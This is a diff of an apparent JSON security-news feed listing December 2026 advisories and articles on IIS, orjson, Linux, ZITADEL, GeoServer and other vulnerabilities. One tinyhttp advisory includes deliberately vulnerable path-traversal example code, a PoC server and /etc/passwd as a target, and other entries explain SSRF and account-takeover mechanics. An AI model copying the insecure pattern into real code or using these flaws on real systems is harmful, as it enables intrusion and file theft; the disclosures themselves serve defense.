-      "id": "https://isc.sans.edu/diary/rss/33594",
-      "title": "Threat Hunting With Cloudflare's GraphQL Analytics API, (Wed, Dec 9th)",
-      "summary": "How can you know if you are being targeted with attacks like NemesIIS if you have a CloudFlare Web Application Firewall (WAF)? Everything in this diary assumes one thing about your setup. Your site sits behind a WAF, and the origin server only accepts requests that come through it. By origin, I mean the server that actually hosts the site. Anything that tries to reach the origin on its own IP address, on another port or by any other route around the WAF gets no answer. If that is not the case yet, the GraphQL datasets will be missing whatever an attacker chooses to send directly. The techniques below lose most of their value in that situation, so it is worth closing that gap first. The What to Do section near the end explains how to close it and how to check it from the outside.",
-      "link": "https://isc.sans.edu/diary/rss/33594",
-      "published": "2026-12-09T18:12:08+00:00",
-      "source": "SANS Internet Storm Center",
-      "tags": [
-        "sans",
-        "isc"
-      ],
-      "cve_ids": [
-        "CVE-2025-55182"
-      ],
-      "in_kev": true,
-      "kev_date_added": "2025-12-05",
-      "kev_due_date": "2025-12-12",
-      "kev_vendor": "Meta",
-      "kev_product": "React Server Components",
-      "kev_ransomware": true,
       "is_zero_day": true,
       "is_high_severity": false,
       "is_priority_product": false,
-      "epss": 0.99731,
-      "epss_percentile": 0.99952,
-      "stack_match": []
+      "epss": 0.99979,
+      "epss_percentile": 0.99979,
+      "stack_match": [
+        "chromium"
+      ]
     },
     {
-      "id": "https://www.bleepingcomputer.com/news/security/hashicorp-confirms-terraform-cloud-breach-suspends-services/",
-      "title": "HashiCorp confirms Terraform cloud breach, suspends services",
-      "summary": "IBM subsidiary HashiCorp has suspended its HCP Terraform cloud services after discovering that attackers gained unauthorized access to the environment, as the company continues to investigate a security breach disclosed earlier this week. [...]",
-      "link": "https://www.bleepingcomputer.com/news/security/hashicorp-confirms-terraform-cloud-breach-suspends-services/",
-      "published": "2026-12-09T23:05:10+00:00",
+      "id": "https://www.bleepingcomputer.com/news/security/microsoft-releases-emergency-patch-for-new-iis-zero-day-exploited-in-attacks/",
+      "title": "Microsoft releases emergency patch for new IIS zero-day exploited in attacks",
+      "summary": "Microsoft has released emergency out-of-band security updates to patch a new critical Internet Information Services (IIS) vulnerability that attackers exploited in zero-day attacks. [...]",
+      "link": "https://www.bleepingcomputer.com/news/security/microsoft-releases-emergency-patch-for-new-iis-zero-day-exploited-in-attacks/",
+      "published": "2026-12-10T20:18:19+00:00",
       "source": "Bleeping Computer",
       "tags": [
         "news",
@@ -295,20 +512,18 @@
       "is_priority_product": false,
       "epss": null,
       "epss_percentile": null,
-      "stack_match": [
-        "terraform"
-      ]
+      "stack_match": []
     },
     {
-      "id": "https://www.securityweek.com/ics-patch-tuesday-siemens-schneider-close-out-the-year/",
-      "title": "ICS Patch Tuesday: Siemens, Schneider Close Out the Year",
-      "summary": "Siemens and Schneider Electric published over a dozen advisories on December\u2019s Patch Tuesday, with some Siemens flaws still unpatched. The post ICS Patch Tuesday: Siemens, Schneider Close Out the Year appeared first on SecurityWeek .",
-      "link": "https://www.securityweek.com/ics-patch-tuesday-siemens-schneider-close-out-the-year/",
-      "published": "2026-12-09T13:39:14+00:00",
-      "source": "SecurityWeek",
+      "id": "https://thehackernews.com/2026/12/python-library-with-238-million-monthly.html",
+      "title": "Python Library With 238 Million Monthly Downloads Has Unpatched Code Execution Flaws",
+      "summary": "Unpatched flaws in orjson, a widely used JSON library for Python, can let attackers run their own code and change what applications read from the JSON they parse, the security firm Trail of Bits and OpenAI said today.\n\nThe attacks work when an application serializes or parses data that an attacker can influence, and both teams demonstrated them in testing. No fixed orjson release exists, and the",
+      "link": "https://thehackernews.com/2026/12/python-library-with-238-million-monthly.html",
+      "published": "2026-12-10T17:43:18+00:00",
+      "source": "The Hacker News Security",
       "tags": [
         "news",
-        "research"
+        "zeroday"
       ],
       "cve_ids": [],
       "in_kev": false,
@@ -322,6 +537,99 @@
       "is_priority_product": false,
       "epss": null,
       "epss_percentile": null,
+      "stack_match": [
+        "python"
+      ]
+    },
+    {
+      "id": "https://thehackernews.com/2026/12/two-new-linux-tcpip-bugs-give-low.html",
+      "title": "Two New Linux TCP/IP Bugs Give a Low-Privilege Account Root Without a User Namespace",
+      "summary": "Two flaws in the Linux kernel's TCP/IP code can let an ordinary local user gain root on an unpatched machine, security researcher Hyunwoo Kim reported yesterday.\n\nHis exploits did not need a user namespace, a kernel feature that defenders often restrict to make this kind of attack harder. Fixes for both are already in the main Linux branches.\n\nThe flaws sit in how the kernel handles network",
+      "link": "https://thehackernews.com/2026/12/two-new-linux-tcpip-bugs-give-low.html",
+      "published": "2026-12-10T16:23:21+00:00",
+      "source": "The Hacker News Security",
+      "tags": [
+        "news",
+        "zeroday"
+      ],
+      "cve_ids": [],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": true,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": null,
+      "epss_percentile": null,
+      "stack_match": [
+        "linux"
+      ]
+    },
+    {
+      "id": "https://blog.trailofbits.com/2026/12/10/unpatched-critical-vulnerabilities-in-orjson/",
+      "title": "Unpatched critical vulnerabilities in orjson",
+      "summary": "Unpatched vulnerabilities in orjson , a Python library for working with JSON, can allow arbitrary code execution when serializing untrusted data and allow attackers to alter what an application reads when parsing untrusted JSON. Trail of Bits and OpenAI independently found vulnerabilities in the library, and both teams demonstrated code execution in their tests. We consider these vulnerabilities to be a severe risk, as about 3,000 packages depend on orjson directly and 17,000 depend on it indirectly; the library is downloaded around eight million times per day. There is no patched upstream release of orjson . Despite repeated outreach attempts, the maintainer did not acknowledge or fix these vulnerabilities. Starting on August 6, 2026 , Trail of Bits reached out to the maintainer twice, and OpenAI and CERT also tried to make contact. Seth Larson from the Python Software Foundation received only a single reply from the maintainer, and followed up several times. Meanwhile, the maintainer shipped two new orjson releases without fixing the reported issues. If you use orjson , migrate to the Python standard library\u2019s json module or to pydantic_core if they meet your performance and API needs. If you can\u2019t switch right away, use meteorjson , our temporary fork, while you plan a longer-term migration. Affected versions include the latest orjson 3.13.0 version, the entire 3.12.x and 3.11.x series, and releases going back at least to orjson 3.10.6 (released in July 2024). Older versions may also be affected, so do not downgrade as a workaround. What we demonstrated The vulnerabilities we found are exploitable under real-world conditions. The video below shows one of these exploits in a demo app: Video: An orjson exploit in a demo app Meanwhile, a cache-poisoning deserialization vulnerability offers a pathway to privilege escalation. OpenAI researchers discovered that a weak hash function in an orjson key-value caching optimization can be misused to forge or rewrite JSON payl",
+      "link": "https://blog.trailofbits.com/2026/12/10/unpatched-critical-vulnerabilities-in-orjson/",
+      "published": "2026-12-10T12:00:00+00:00",
+      "source": "Trail of Bits Blog",
+      "tags": [
+        "ai",
+        "research",
+        "audit"
+      ],
+      "cve_ids": [
+        "CVE-2026-111182",
+        "CVE-2026-111186",
+        "CVE-2026-111189",
+        "CVE-2026-120505",
+        "CVE-2026-120506"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": true,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.00409,
+      "epss_percentile": 0.37148,
+      "stack_match": [
+        "python"
+      ]
+    },
+    {
+      "id": "https://isc.sans.edu/diary/rss/33604",
+      "title": "The Best Gift You Can Give This Holiday Season: A Secure Network, (Thu, Dec 10th)",
+      "summary": "Back in January 2025, I wrote a diary about a 12-year-old Netgear router vulnerability being actively exploited in the wild to install a Monero cryptocurrency miner [1]. The vulnerability was first disclosed in May 2013, but its CVE entry (CVE-2024-12847, CVSS 3.1 score 9.8) was formally assigned only on 10 January 2025. I wrapped up that diary by reminding everyone to take a moment to ensure their routers are up to date.",
+      "link": "https://isc.sans.edu/diary/rss/33604",
+      "published": "2026-12-11T00:05:04+00:00",
+      "source": "SANS Internet Storm Center",
+      "tags": [
+        "sans",
+        "isc"
+      ],
+      "cve_ids": [
+        "CVE-2024-12847",
+        "CVE-2023-41345",
+        "CVE-2024-12912",
+        "CVE-2025-2492"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": true,
+      "is_high_severity": false,
+      "is_priority_product": false,
+      "epss": 0.55861,
+      "epss_percentile": 0.99076,
       "stack_match": []
     },
     {
@@ -350,96 +658,11 @@
       "stack_match": []
     },
     {
-      "id": "CVE-2026-110796",
-      "title": "ZITADEL: Unauthenticated account takeover via passkey enrollment on Login V1 and Login V2",
-      "summary": "### Summary\n\nZITADEL\u2019s hosted login UIs allowed an unauthenticated attacker who knows only a victim\u2019s login name to register an attacker-controlled passkey (or other authenticator) on the victim\u2019s account, then complete login as that user. Enrollment was accepted on an identify-only login session/request\u2014after the username was submitted, but before any password or other primary factor was verified.\n\n### Impact\n\nAn attacker who knows a valid login name can take over the corresponding account without knowing the password, using an existing passkey, completing MFA, or interacting with the victim.\n\nThis affects applications that authenticate users through ZITADEL\u2019s hosted **Login V2** and/or legacy **Login V1** UI (OIDC/SAML). Existing passwords or second factors on the account do not prevent enrollment of the additional attacker-controlled authenticator.\n\nLegitimate passkey registration via emailed init/registration codes is unaffected in intent; the vulnerability was that login flows accepted enrollment without that proof of possession (or a prior authentication).\n\n### Affected Versions\n\nSystems running one of the following versions are affected:\n\n* **4.x:** `4.0.0` through `4.16.1` (including RC versions)\n* **3.x:** `3.0.0` through `3.4.13` (including RC versions)\n\n### Patches\n\nThe vulnerability has been addressed in the latest releases. Login V2 now requires a verified primary factor (or a legitimate onboarding/user-verification path) before authenticator enrollment. Login V1 no longer allows passwordless setup from an auth request and only accepts the emailed init-code registration path.\n\n* **4.x**: Upgrade to $\\ge$ [4.16.2](https://github.com/zitadel/zitadel/releases/tag/v4.16.2)\n* **3.x**: Upgrade to $\\ge$ [3.4.14](https://github.com/zitadel/zitadel/releases/tag/v3.4.14)\n\n### Workarounds\n\nThe recommended solution is to upgrade to a patched version. There is no configuration that fully closes this gap on unpatched versions.\n\n### Questions\n\nIf you have any question",
-      "link": "https://github.com/advisories/GHSA-45f2-5q3r-xgg6",
-      "published": "2026-12-09T19:50:49Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-110796"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": true,
-      "is_high_severity": false,
-      "is_priority_product": false,
-      "epss": 0.00935,
-      "epss_percentile": 0.62285,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-102287",
-      "title": "Apollo Router: Stack overflow (DoS) in query planner via duplicate `@defer` labels",
-      "summary": "### Impact\nThis is a denial-of-service vulnerability. It does not permit unauthorized access to data, does not allow modification of data, and does not permit code execution.\n\nWhen an operation contains two nested `@defer` inline fragments sharing an identical `label` value, the query planner enters unbounded recursion, resulting in a stack overflow and abnormal termination of the affected process.\n\nAny party capable of submitting a GraphQL operation to a supergraph served by an affected version of Apollo Router with `@defer` enabled (`enable_defer`, which is enabled by default) may be able to trigger this condition. No privileges beyond the ability to submit GraphQL operations to the endpoint are required. If the endpoint permits unauthenticated access, the condition can be triggered without authentication. The result is termination of the Router process handling the request, which may disrupt service availability for that instance until it is restarted or otherwise recovers, consistent with the affected deployment's fault-tolerance configuration.\n\nNo evidence of exploitation in the wild is known to Apollo at the time of publication. This advisory is issued as a precautionary disclosure following internal discovery.\n\n### Patches\n\nThis vulnerability has been patched in two release lines of Apollo Router:\n- v2.16.1 and later (latest release line and current LTS)\n- v2.10.5 and later, for users on the v2.10 LTS release line, for which the end of support is September 2026\n\nUsers on Router versions between v2.10 and v2.16 \u2014 specifically v2.11 through v2.15 \u2014 are not covered by a patch release and remain affected. Apollo recommends that users on any affected version either upgrade to v2.16.1+ or move to the v2.10 LTS line at v2.10.5+, whichever is more practical for their environment. Apollo recommends that all users of affected versions upgrade at their earliest opportunity.\n\n### Workarounds\nUsers who are unable to upgrade immediately may mitigate this vulnerability by d",
-      "link": "https://github.com/advisories/GHSA-gr6h-4wpf-xp52",
-      "published": "2026-12-09T19:37:09Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-102287"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": true,
-      "is_high_severity": false,
-      "is_priority_product": false,
-      "epss": 0.01211,
-      "epss_percentile": 0.69731,
-      "stack_match": []
-    },
-    {
-      "id": "https://www.securityweek.com/fortinet-warns-of-exploited-fortimanager-vulnerability/",
-      "title": "Fortinet Warns of Exploited FortiManager Vulnerability",
-      "summary": "Tracked as CVE-2026-147577, the critical-severity improper authentication flaw can be exploited via crafted HTTP or HTTPS requests. The post Fortinet Warns of Exploited FortiManager Vulnerability appeared first on SecurityWeek .",
-      "link": "https://www.securityweek.com/fortinet-warns-of-exploited-fortimanager-vulnerability/",
-      "published": "2026-12-10T11:32:54+00:00",
-      "source": "SecurityWeek",
-      "tags": [
-        "news",
-        "research"
-      ],
-      "cve_ids": [
-        "CVE-2026-147577"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": true,
-      "epss": null,
-      "epss_percentile": null,
-      "stack_match": [
-        "fortinet"
-      ]
-    },
-    {
       "id": "https://security.paloaltonetworks.com/CVE-2026-0343",
       "title": "CVE-2026-0343 PAN-OS: Authenticated Remote Code Execution (RCE) (Severity: MEDIUM)",
       "summary": "",
       "link": "https://security.paloaltonetworks.com/CVE-2026-0343",
-      "published": "2026-12-09T22:20:00+00:00",
+      "published": "2026-12-10T17:30:00+00:00",
       "source": "Palo Alto Security Advisories",
       "tags": [
         "network",
@@ -459,16 +682,16 @@
       "is_zero_day": false,
       "is_high_severity": true,
       "is_priority_product": true,
-      "epss": null,
-      "epss_percentile": null,
+      "epss": 0.00597,
+      "epss_percentile": 0.50166,
       "stack_match": []
     },
     {
-      "id": "CVE-2026-133293",
-      "title": "Microsoft Security Advisory CVE-2026-133293 - .NET Remote Code Execution Vulnerability",
-      "summary": "## Executive summary\n\nMicrosoft is releasing this security advisory to provide information about a vulnerability in .NET. This advisory provides guidance on updating affected applications and components.\n\nReusing a SocketAsyncEventArgs instance after SendPacketsAsync can leave stale buffer pointers, which can allow an attacker to execute code over a network.\n\n## Announcement\n\nAnnouncement for this issue can be found at https://github.com/dotnet/announcements/issues/533\n\n## CVSS Details\n\n- **Version:** 3.1\n- **Severity:** High\n- **Score:** 8.1 (base score)\n- **Vector:** `CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H/E:U/RL:O/RC:C`\n- **Weakness:** CWE-416 (Use After Free)\n\n## Affected Platforms\n\n- **Platforms:** Windows\n- **Architectures:** All\n\n## <a name=\"affected-packages\"></a>Affected Packages\n\nThe tables list affected version ranges and fixed package versions. Runtime and standalone deliveries are listed separately.\n\n### .NET 10.0 - affected runtime packages\n\nPackage | Affected version | Patched version\n--- | --- | ---\n[Microsoft.NETCore.App.Runtime.win-arm64](https://www.nuget.org/packages/Microsoft.NETCore.App.Runtime.win-arm64) | >= 10.0.0, <= 10.0.15 | 10.0.16\n[Microsoft.NETCore.App.Runtime.win-x64](https://www.nuget.org/packages/Microsoft.NETCore.App.Runtime.win-x64) | >= 10.0.0, <= 10.0.15 | 10.0.16\n[Microsoft.NETCore.App.Runtime.win-x86](https://www.nuget.org/packages/Microsoft.NETCore.App.Runtime.win-x86) | >= 10.0.0, <= 10.0.15 | 10.0.16\n\n### .NET 11.0 - affected runtime packages\n\nPackage | Affected version | Patched version\n--- | --- | ---\n[Microsoft.NETCore.App.Runtime.win-arm64](https://www.nuget.org/packages/Microsoft.NETCore.App.Runtime.win-arm64) | = 11.0.0 | 11.0.1\n[Microsoft.NETCore.App.Runtime.win-x64](https://www.nuget.org/packages/Microsoft.NETCore.App.Runtime.win-x64) | = 11.0.0 | 11.0.1\n[Microsoft.NETCore.App.Runtime.win-x86](https://www.nuget.org/packages/Microsoft.NETCore.App.Runtime.win-x86) | = 11.0.0 | 11.0.1\n\n## Advisory FAQ\n\n### <a nam",
-      "link": "https://github.com/advisories/GHSA-f3q6-ghr7-mw27",
-      "published": "2026-12-10T00:33:48Z",
+      "id": "CVE-2026-85722",
+      "title": "tinyhttp: Path Traversal in `res.sendFile()` and `res.download()` when `root` option is not specified.",
+      "summary": "### Summary\n`res.sendFile()` and `res.download()` in `@tinyhttp/send` v2.2.5 fail to check for directory traversal sequences (`../`) when the `root` option is omitted. This allows an attacker to read **any file on the server filesystem** accessible to the Node.js process (including `/etc/passwd`).\n\n### Details\nVulnerable part of the code:\nfile: `@tinyhttp/send/dist/sendFile.js` (lines 30\u201337)\n```js\nconst filePath = root\n    ? (() => {\n        const normalizedPath = normalize(`.${sep}${path}`);\n        if (UP_PATH_REGEXP.test(normalizedPath))\n            throw new TypeError('path must not contain \"..\"');\n        return join(root, normalizedPath);\n      })()\n    : path;   // \u2190 NO CHECK when root is undefined\n```\n\nSecurity check with error `TypeError('path must not contain \"..\"');`  is only performed if root is specified. If it is not specified, path traversal is possible.\n\n#### Citation from documentation:\n```\nres.sendFile\nSends a file by piping a stream to response. It also checks for extension to set a proper Content-Type header field.\nPath argument must be absolute. To use a relative path, specify the root option first.\nres.sendFile('song.mp3', { root: process.cwd() }, (err) => console.log(err))\n```\n\n#### Security Consideration\n\nCheck for presence of \"..\" (path traversal) should be performed even for absolute paths as developers may implement file download with following pattern:\n```js\napp.get('/file', (req, res) => {\n    res.sendFile('/var/uploads/' + req.query.name);   // \u2190 vulnerable\n});\n```\n\n### PoC\n```js\nimport { App } from '@tinyhttp/app';\nimport { createReadStream } from 'node:fs';\nimport { resolve } from 'node:path';\n\nconst app = new App();\n\n// \u2500\u2500\u2500 VULNERABLE: download()\napp.get('/vuln-download', (req, res) => {\n  const file = req.query.file || 'hello.txt';\n  try {\n    res.download(\"/tmp/uploads/\"+file);\n  } catch (err) {\n    res.status(500).send(`Error: ${err.message}`);\n  }\n});\n\napp.listen(3000, () => console.log('PoC server on http://localhost:3000'));\n``",
+      "link": "https://github.com/advisories/GHSA-6j45-w2wp-gg6g",
+      "published": "2026-12-11T00:37:22Z",
       "source": "GitHub Security Advisories",
       "tags": [
         "github",
@@ -476,263 +699,7 @@
         "oss"
       ],
       "cve_ids": [
-        "CVE-2026-133293"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00819,
-      "epss_percentile": 0.58773,
-      "stack_match": [
-        "windows"
-      ]
-    },
-    {
-      "id": "CVE-2026-141398",
-      "title": "Carbon: isoFormat() and translatedFormat() take quadratic time in the length of the format string",
-      "summary": "### Summary\n\n`Carbon::isoFormat()` walks the format with `mb_substr($format, $i, 1)`, copies the remainder of the format with `mb_substr($format, $i)` for every character, and splices the output of every unit token and macro-format back into `$format`. Each of those steps is linear in the format length, so the method is quadratic in the number of tokens, with a large constant from `mb_*` on UTF-8. `translatedFormat()` has the same per-character `mb_substr()` loop and then calls `isoFormat()`.\n\nA 32 KB format of `x` tokens takes 27 s on PHP 8.5; 8 KB of `LLLL` takes 3.6 s; `rawFormat()` on the same input takes 1 ms. This only matters where the format string is user-controlled (a \"custom date format\" preference is the typical case), which is why I would also accept this being handled as a plain performance fix rather than an advisory.\n\nTested on 3.15.1; the splicing code is present in every 2.x and 3.x release. \n\n### Details\n\nTested on 3.15.1 (commit ce0e5636) with PHP 8.5.12.\n\nAffected methods: `Carbon\\Traits\\Date::isoFormat()` (`src/Carbon/Traits/Date.php`, around lines 2327\u20132425) and `Date::translatedFormat()` (around lines 2483\u20132553), on `Carbon`, `CarbonImmutable` and anything using the trait. `format()` is affected only when the application has installed `translatedFormat`/`isoFormat` as its format function (`Carbon::setFormatFunction()` or the `formatFunction` setting). `createFromIsoFormat()` is not affected (it uses `preg_replace_callback`, linear: 100 KB in 7 ms).\n\nIn `isoFormat()`, for each position `$i`:\n\n1. `$char = mb_substr($format, $i, 1)` and `$input = mb_substr($format, $i)` both rescan the UTF-8 string from the start, O(n) each.\n2. For a unit token the output is spliced into the format, `$format = mb_substr($format, 0, $i).$sequence.mb_substr($format, $i + mb_strlen($code))`, and `$length = mb_strlen($format)` is recomputed: O(n) per token.\n3. For a macro-format (`L`, `LL`, `LT`, \u2026) the ~10\u201335 character expansion is spliced in the same way and then ",
-      "link": "https://github.com/advisories/GHSA-2v85-79j8-g549",
-      "published": "2026-12-10T00:02:50Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-141398"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00793,
-      "epss_percentile": 0.57983,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-137193",
-      "title": "protobufjs: Malformed protobuf input can be decoded across field and message boundaries",
-      "summary": "## Summary\n\nAffected versions of protobufjs did not consistently stop decoding at the active boundary of a field or nested message. Malformed nested messages, map entries, packed fields, groups, or unknown fields could therefore consume bytes belonging to following fields or outer messages, provided those bytes remained within the overall input buffer.\n\nThis affects reflection-based binary decoding and generated static code. Valid protobuf wire data is not affected.\n\n## Impact\n\nThe direct effect is incorrect decoding of malformed protobuf wire data. Fields may be interpreted at the wrong level of the message structure or omitted from their intended location.\n\nApplication-level security impact requires an additional trust boundary, such as an application combining attacker-controlled and trusted wire data, or one component validating a payload that protobufjs subsequently interprets differently. In such cases, relocated or omitted fields could affect application decisions based on their location, presence, or value.\n\n## Preconditions\n\n* The application must decode malformed attacker-controlled or attacker-influenced protobuf wire data.\n* The crafted input must cause a field read to cross its active field or message boundary while remaining within the overall input buffer.\n* For security impact beyond incorrect decoding, the affected buffer must cross an additional trust or interpretation boundary, and the application must act on the relocated or omitted fields.\n\n## Workarounds\n\nUpgrade to a patched version of protobufjs.\n\nApplications using static modules generated by `pbjs` or `protoc-gen-pbjs` should regenerate those modules with a patched version of `protobufjs-cli`. If immediate upgrade is not possible, avoid combining attacker-controlled and trusted wire data.",
-      "link": "https://github.com/advisories/GHSA-85hq-9rm8-3w8q",
-      "published": "2026-12-09T23:59:17Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-137193"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00528,
-      "epss_percentile": 0.46356,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-129294",
-      "title": "GeoServer: Two Chained Flaws \u2192 Unauthenticated Style Planting + Stored XSS Against Admin (GeoServer OGC API Styles + Web Admin)",
-      "summary": "The OGC API Styles community module provides create, update and delete operations for styles. These operations were\navailable without any authorization, so an unauthenticated user could add a new style, overwrite any global style,\nor remove any global style, including styles used by published layers. The equivalent REST API operations\n(`/rest/styles`) are restricted to administrators.\n\n### Impact\n\nWhen the OGC API Styles module is installed, an anonymous attacker can create, replace or delete styles, changing or\nbreaking the rendering of published layers.\n\nA planted style name could also be used to reach the stored XSS in the style editor, [GHSA-3xvw-cfcr-v3h7](https://github.com/geoserver/geoserver/security/advisories/GHSA-3xvw-cfcr-v3h7), without\nan account.\n\n### Details\n\nRequests to `/ogc/styles/v1` fall under the default security filter chain, which allows anonymous access, and the\ndefault `services.properties` has no `styles` rules. The `addStyle`, `updateStyle`, `deleteStyle`,\n`updateStyleMetadata` and `patchStyleMetadata` handlers wrote to the catalog without any further access check.\n\n### Mitigation\n\nRestrict OGC API Styles write operations to administrators by adding service security rules, in\n**Security > Services** or `security/services.properties` in the data directory:\n\n```\nstyles.addStyle=ROLE_ADMINISTRATOR\nstyles.updateStyle=ROLE_ADMINISTRATOR\nstyles.deleteStyle=ROLE_ADMINISTRATOR\nstyles.updateStyleMetadata=ROLE_ADMINISTRATOR\nstyles.patchStyleMetadata=ROLE_ADMINISTRATOR\n```\n\nAlternatively remove the OGC API Styles community module.\n\n### Resolution\n\nPatched for:\n* GeoServer 3.0.2\n* GeoServer 2.28.6\n* GeoServer 2.27.7\n\nOGC API Styles management (create, update, delete) is now disabled by default. To use it, enable the\n\"Manage styles\" conformance class (GeoServer 3.0.2: **Services > Styles** page; GeoServer 2.28.6 and 2.27.7:\nset `OGCAPI_STYLES_MANAGE=true`), and add the service security rules shown under Mitigation so only\nadministrators can manage styl",
-      "link": "https://github.com/advisories/GHSA-65mr-5frw-93xf",
-      "published": "2026-12-09T23:01:48Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-129294"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00572,
-      "epss_percentile": 0.48864,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-120709",
-      "title": "MapFish Print: Unauthenticated SSRF and File Read via mapfish-print Legends Icon URL",
-      "summary": "The GeoServer printing extension (mapfish-print) allowed an unauthenticated print request to supply legend icon URLs that were fetched without checking the `hosts:` allowlist in the print `config.yaml`. This allowed server-side requests to arbitrary hosts and reading local image files with `file://` URLs.\n\nOnly print layouts containing a `!legends` block are affected. The default layouts shipped with GeoServer do not include `!legends`.\n\n### Impact\n\n* Server-side request forgery to any URL reachable from the GeoServer host, bypassing the `hosts:` allowlist.\n* Local image files (PNG, JPEG, GIF, TIFF, BMP) can be embedded in the generated PDF using `file://` URLs. Other files are not returned, but differing errors reveal whether a file exists.\n* Requires the printing extension to be installed and a print layout with `!legends`.\n\n### Details\n\nMap layer URLs are validated by `Config.validateUri()` against the `hosts:` allowlist before fetching. The legend renderer (`LegendsBlock`) passed the `icon` values from the print spec `legends` array directly to `PDFUtils.loadImageFromUrl()` without this check. That method accepts plain file paths, `file://`, `data:` and any `http(s)://` URL. Icons containing `image%2Fsvg%2Bxml` were rendered through Batik, which could also fetch resources referenced by the SVG.\n\n### Mitigation\n\nRemove the `!legends` block from the print layouts in `printing/config.yaml`, or remove the printing extension if it is not used.\n\n### Resolution\n\nmapfish-print-v2 now loads legend icon URLs, including SVG icons, through a single method that applies the `hosts:` allowlist.\n\n* GeoServer 2.27.7, 2.28.6, 3.0.2\n* mapfish-print-v2 2.3.7, 2.4.2, 2.5.1",
-      "link": "https://github.com/advisories/GHSA-9vfc-p7x6-xxwh",
-      "published": "2026-12-09T22:52:41Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-120709"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00516,
-      "epss_percentile": 0.45575,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-120706",
-      "title": "GeoServer: Unauthenticated SSRF and Arbitrary File Read via WPS Inline VRT to Native GDAL",
-      "summary": "### Description\n\nThe WPS GeoTIFF input decoder wrote inline raster input to a temporary file, and offered it to every registered\nraster format to find a reader. When the GDAL extension and native GDAL are installed, this includes GDAL formats,\nwhich identify files by content.\n\nA GDAL virtual raster (VRT) document supplied inline, but declared as `image/tiff`, was therefore opened by native GDAL\nduring format detection. GDAL processes VRT source references while opening the document, including `/vsicurl/` URLs\nand local files.\n\nInline input contains no URL, so GeoServer URL checks are not applied.\n\n### Impact\n\nAn unauthenticated attacker could send a WPS Execute request that causes GeoServer to make HTTP requests to other\nservers (SSRF), and read local files accessible to the GeoServer process.\n\nThis applies to installations where:\n- The WPS extension is installed, and WPS allows anonymous access (the default).\n- The GDAL extension is installed, with native GDAL available.\n\nGeoServer installations without native GDAL are not affected.\n\n### Mitigation\n\nUse one of:\n* Remove the GDAL extension, or the native GDAL library.\n* Restrict WPS to trusted roles with service security.\n* Disable the GDAL VRT driver with the environment variable `GDAL_SKIP=VRT`.\n\nGDAL 3.12 and newer restrict raw raster band sources to files next to the VRT by default\n(`GDAL_VRT_RAWRASTERBAND_ALLOWED_SOURCE`), which limits the local file read, but not requests to other servers.\n\n### Resolution\n\nPatched for:\n* GeoServer 3.0.2\n* GeoServer 2.28.6\n* GeoServer 2.27.7\n\nWPS GeoTIFF inputs are now read with the GeoTIFF format only, input that is not a GeoTIFF is rejected.\n\n### Related\n\n* [#10004](https://github.com/geoserver/geoserver/pull/10004)\n* [GHSA-xqwh-vc83-cp7g](https://github.com/GeoWebCache/geowebcache/security/advisories/GHSA-xqwh-vc83-cp7g)\n* [GDAL security considerations, 